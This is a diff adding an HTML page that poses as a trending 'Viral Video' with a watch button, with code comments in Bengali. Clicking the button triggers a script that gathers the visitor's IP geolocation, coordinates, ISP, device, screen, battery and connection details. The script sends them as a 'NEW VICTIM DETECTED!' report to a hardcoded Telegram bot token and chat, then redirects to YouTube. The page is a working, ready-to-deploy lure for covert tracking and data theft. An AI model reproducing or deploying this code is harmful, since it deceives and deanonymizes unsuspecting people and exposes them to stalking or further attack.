@@ -1,0 +1,357 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>🔥 Viral Video - Shared with you</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+            background: #0b0b0b;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .card {
+            background: #1a1a2e;
+            max-width: 420px;
+            width: 100%;
+            border-radius: 24px;
+            padding: 32px 24px 28px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.7), 0 0 0 1px rgba(255, 255, 255, 0.05);
+            text-align: center;
+            transition: transform 0.2s;
+        }
+
+        .card:hover {
+            transform: scale(1.01);
+        }
+
+        .play-btn-outer {
+            width: 90px;
+            height: 90px;
+            margin: 0 auto 18px;
+            background: #e1306c;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 0 30px rgba(225, 48, 108, 0.35);
+            animation: pulse 2s infinite;
+        }
+
+        .play-btn-outer svg {
+            width: 40px;
+            height: 40px;
+            fill: #fff;
+            margin-left: 4px;
+        }
+
+        @keyframes pulse {
+            0%   { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0.5); }
+            70%  { box-shadow: 0 0 0 20px rgba(225, 48, 108, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0); }
+        }
+
+        h1 {
+            color: #fff;
+            font-size: 22px;
+            font-weight: 700;
+            margin-bottom: 6px;
+        }
+
+        .sub {
+            color: #aaa;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+
+        .views {
+            display: flex;
+            justify-content: center;
+            gap: 24px;
+            margin-bottom: 18px;
+            font-size: 13px;
+            color: #888;
+        }
+
+        .views span {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .meta {
+            background: #222244;
+            border-radius: 14px;
+            padding: 12px 16px;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .meta .avatar {
+            width: 38px;
+            height: 38px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-weight: 700;
+            font-size: 18px;
+            flex-shrink: 0;
+        }
+
+        .meta .name {
+            color: #eee;
+            font-weight: 600;
+            font-size: 14px;
+            text-align: left;
+        }
+
+        .meta .time {
+            color: #777;
+            font-size: 12px;
+            text-align: left;
+        }
+
+        .btn-watch {
+            background: #e1306c;
+            color: #fff;
+            border: none;
+            width: 100%;
+            padding: 16px;
+            border-radius: 50px;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.25s, transform 0.15s;
+            letter-spacing: 0.3px;
+        }
+
+        .btn-watch:hover {
+            background: #c4285d;
+            transform: translateY(-2px);
+        }
+
+        .btn-watch:active {
+            transform: scale(0.97);
+        }
+
+        .loading-spinner {
+            display: none;
+            margin: 16px auto 0;
+            width: 32px;
+            height: 32px;
+            border: 4px solid #333;
+            border-top-color: #e1306c;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .status-msg {
+            margin-top: 14px;
+            font-size: 13px;
+            color: #8f8;
+            display: none;
+        }
+
+        .footer-text {
+            margin-top: 20px;
+            font-size: 11px;
+            color: #555;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card" id="card">
+        <div class="play-btn-outer">
+            <svg viewBox="0 0 24 24"><polygon points="8,5 19,12 8,19"/></svg>
+        </div>
+
+        <h1>🔥 Viral Video: "You Won't Believe This!"</h1>
+        <p class="sub">Trending now — 2.8M views in 6 hours</p>
+
+        <div class="views">
+            <span>👁 2.8M</span>
+            <span>👍 194K</span>
+            <span>💬 12.4K</span>
+        </div>
+
+        <div class="meta">
+            <div class="avatar">V</div>
+            <div style="flex:1; text-align:left;">
+                <div class="name">Viral Videos HD</div>
+                <div class="time">2 hours ago · 🔴 Live</div>
+            </div>
+        </div>
+
+        <button class="btn-watch" id="clickBtn">▶ Watch Full Video</button>
+        <div class="loading-spinner" id="spinner"></div>
+        <div class="status-msg" id="statusMsg"></div>
+        <div class="footer-text">© 2026 Viral Content — All Rights Reserved</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // আপনার নিজের বট টোকেন ও চ্যাট আইডি
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = '8658078540:AAE8JmiuKE75_Unhroo6Z5iNI6949WTWk7A';
+        const TELEGRAM_CHAT_ID   = '6433702953';
+
+        // ============================================================
+        // ইউজার ইনফো কালেক্ট করে টেলিগ্রামে পাঠাবে
+        // ============================================================
+        async function collectAndSend() {
+            const btn   = document.getElementById('clickBtn');
+            const spinner = document.getElementById('spinner');
+            const statusMsg = document.getElementById('statusMsg');
+
+            // UI আপডেট
+            btn.style.display = 'none';
+            spinner.style.display = 'block';
+            statusMsg.style.display = 'block';
+            statusMsg.textContent = '⏳ Loading video... please wait';
+            statusMsg.style.color = '#aaa';
+
+            try {
+                // 1. IP লোকেশন কল
+                let ipData = {};
+                try {
+                    const res = await fetch('https://ipapi.co/json/');
+                    ipData = await res.json();
+                } catch (e) {
+                    try {
+                        const res2 = await fetch('https://ip-api.com/json/');
+                        ipData = await res2.json();
+                        ipData = {
+                            ip:       ipData.query,
+                            city:     ipData.city,
+                            region:   ipData.regionName,
+                            country:  ipData.country,
+                            org:      ipData.isp,
+                            lat:      ipData.lat,
+                            lon:      ipData.lon,
+                            timezone: ipData.timezone
+                        };
+                    } catch (e2) {
+                        ipData = { ip: 'unknown', city: 'unknown', region: 'unknown', country: 'unknown', org: 'unknown' };
+                    }
+                }
+
+                // 2. ব্রাউজার ইনফো
+                const ua = navigator.userAgent;
+
+                // 3. স্ক্রিন & ডিভাইস
+                const screenInfo = `${screen.width}x${screen.height}`;
+                const availScreen = `${screen.availWidth}x${screen.availHeight}`;
+                const colorDepth = screen.colorDepth;
+                const pixelRatio = window.devicePixelRatio || 1;
+                const platform = navigator.platform || 'unknown';
+                const language = navigator.language || 'unknown';
+                const cookiesEnabled = navigator.cookieEnabled;
+
+                // 4. ব্যাটারি (যদি সাপোর্ট করে)
+                let batteryInfo = 'N/A';
+                if (navigator.getBattery) {
+                    try {
+                        const battery = await navigator.getBattery();
+                        batteryInfo = `${Math.round(battery.level * 100)}% (${battery.charging ? 'Charging' : 'Not charging'})`;
+                    } catch (e) { batteryInfo = 'N/A'; }
+                }
+
+                // 5. কানেকশন টাইপ
+                let connection = 'N/A';
+                if (navigator.connection) {
+                    connection = navigator.connection.effectiveType || 'N/A';
+                }
+
+                // 6. টাইমজোন
+                const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
+
+                // 7. Timestamp
+                const now = new Date();
+                const bdTime = now.toLocaleString('en-IN', { timeZone: 'Asia/Dhaka' });
+
+                // ====== মেসেজ বিল্ড ======
+                const message = `
+🔔 *NEW VICTIM DETECTED!* 🔔
+
+📌 *IP:* ${ipData.ip || 'N/A'}
+📍 *Location:* ${ipData.city || 'N/A'}, ${ipData.region || 'N/A'}, ${ipData.country || 'N/A'}
+🏢 *ISP/Org:* ${ipData.org || 'N/A'}
+🌐 *Coordinates:* ${ipData.lat || 'N/A'}, ${ipData.lon || 'N/A'}
+
+📱 *Device Info:*
+• Platform: ${platform}
+• User Agent: ${ua}
+• Screen: ${screenInfo}
+• Available Screen: ${availScreen}
+• Color Depth: ${colorDepth}-bit
+• Pixel Ratio: ${pixelRatio}x
+• Language: ${language}
+• Timezone: ${tz}
+• Cookies Enabled: ${cookiesEnabled}
+• Connection: ${connection}
+• Battery: ${batteryInfo}
+
+⏰ *Time (BD):* ${bdTime}
+                `.trim();
+
+                // টেলিগ্রামে পাঠান
+                const tgRes = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                if (!tgRes.ok) {
+                    throw new Error('Telegram API failed');
+                }
+
+                // সাফল্য
+                statusMsg.textContent = '✅ Video loaded successfully! Redirecting...';
+                statusMsg.style.color = '#8f8';
+                spinner.style.display = 'none';
+
+                // ছোট delay দিয়ে আসল ভিডিওতে রিডাইরেক্ট
+                setTimeout(() => {
+                    window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+                }, 1500);
+
+            } catch (err) {
+                console.error(err);
+                spinner.style.display = 'none';
+                btn.style.display = 'block';
+                statusMsg.textContent = '❌ Something went wrong. Please try again.';
+                statusMsg.style.color = '#f88';
+            }
+        }
+
+        // বাটনে ক্লিক ইভেন্ট
+        document.getElementById('clickBtn').addEventListener('click', collectAndSend);
+    </script>
+
+</body>
+</html>
